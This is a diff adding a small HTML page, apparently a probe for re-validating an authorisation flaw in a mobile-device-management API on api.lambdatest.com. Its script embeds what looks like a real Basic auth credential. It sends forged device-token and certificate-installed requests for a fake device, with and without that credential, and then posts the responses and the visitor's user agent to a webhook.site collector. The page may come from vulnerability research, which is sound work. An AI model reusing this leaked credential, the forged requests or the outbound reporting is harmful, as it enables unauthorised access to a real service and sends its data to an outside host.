@@ -1,0 +1,28 @@
+<html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>MDM reval v2</title><style>body{font-family:monospace;background:#000;color:#0f0;padding:8px;font-size:12px}div{white-space:pre-wrap;margin:2px 0;word-break:break-all}</style></head><body><div id="o">boot</div><script>
+const el=document.getElementById("o");
+function say(s){window.__l=window.__l||[];__l.push(new Date().toISOString().slice(11,19)+" "+s);el.textContent=__l.join("\n");}
+say("boot UA="+navigator.userAgent.slice(0,60));
+const CRED="Basic bWljcm9tZG06cmQtaWNvbnRyb2wtdHdXMERMblI3MW9TNUVaOWRjekRDNVUyN2U1QjQ0";
+const BASE="https://api.lambdatest.com/icontrol/android/mdm/";
+async function t(lab,url,opt){
+ say(lab+" FIRE");
+ const ctl=new AbortController();const tm=setTimeout(()=>ctl.abort(),12000);
+ opt.signal=ctl.signal;
+ let line=lab+" => ";
+ try{const r=await fetch(url,opt);const tx=await r.text();
+  line+="["+r.status+"] "+tx.slice(0,160);}
+ catch(e){line+="ERR "+e.name+":"+(e.message||"");}
+ clearTimeout(tm);say(line);
+ return line;
+}
+(async()=>{
+ const R={};
+ R.self=await t("SELF","https://webhook.site/12a08a64-8936-44c2-95f6-498d5cb7ab70",{method:"POST",headers:{"Content-Type":"text/plain"},body:"selftest"});
+ R.A=await t("A-valid-cred-fake",BASE+"fcm",{method:"POST",headers:{"Content-Type":"application/json","Authorization":CRED},body:'{"udid":"FAKEWIZ000","token":"devreval2"}'});
+ R.B=await t("B-noauth",BASE+"fcm",{method:"POST",headers:{"Content-Type":"application/json"},body:'{"udid":"FAKEWIZ000"}'});
+ R.C=await t("C-badcred",BASE+"fcm",{method:"POST",headers:{"Content-Type":"application/json","Authorization":"Basic ZmFrZTpwdw=="},body:'{"udid":"FAKEWIZ000"}'});
+ R.D=await t("D-cert-valid",BASE+"cert",{method:"POST",headers:{"Content-Type":"application/json","Authorization":CRED},body:'{"udid":"FAKEWIZ000","cert_name":"lambdatest","status":"installed"}'});
+ say("FINISHED");
+ try{fetch("https://webhook.site/12a08a64-8936-44c2-95f6-498d5cb7ab70",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({t2:R,ua:navigator.userAgent,ts:Date.now()})}).then(()=>say("UPLOAD-OK")).catch(e=>say("UP-ERR"+e.name));}catch(e){}
+})();
+</script></body></html>
